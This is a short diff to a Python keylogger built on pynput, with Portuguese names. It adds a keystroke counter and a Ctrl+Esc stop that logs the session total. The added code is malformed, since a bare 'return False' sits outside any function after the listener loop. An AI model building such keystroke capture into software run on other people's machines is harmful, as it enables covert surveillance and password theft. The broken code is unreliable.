@@ -96,3 +96,18 @@ with keyboard.Listener(
     on_release = ao_soltar
 ) as listener:
     listener.join()
+
+total_teclas = 0 
+def ao_pressionar(tecla):
+    global app_atual, total_teclas
+    
+    total_teclas += 1
+    teclas_pressionadas.add(tecla)
+
+if (keyboard.Key.ctrl_l in teclas_pressionadas or
+    keyboard.Key.ctrl_r in teclas_pressionadas) and  \
+    keyboard.Key.esc in teclas_pressionadas:
+
+    registrar(f" 💻 total de teclas pressionadas nesta sessao: {total_teclas}")
+    registrar("⛔ keylogger encerrado pelo usuario (ctrl + esc)")
+    return False 
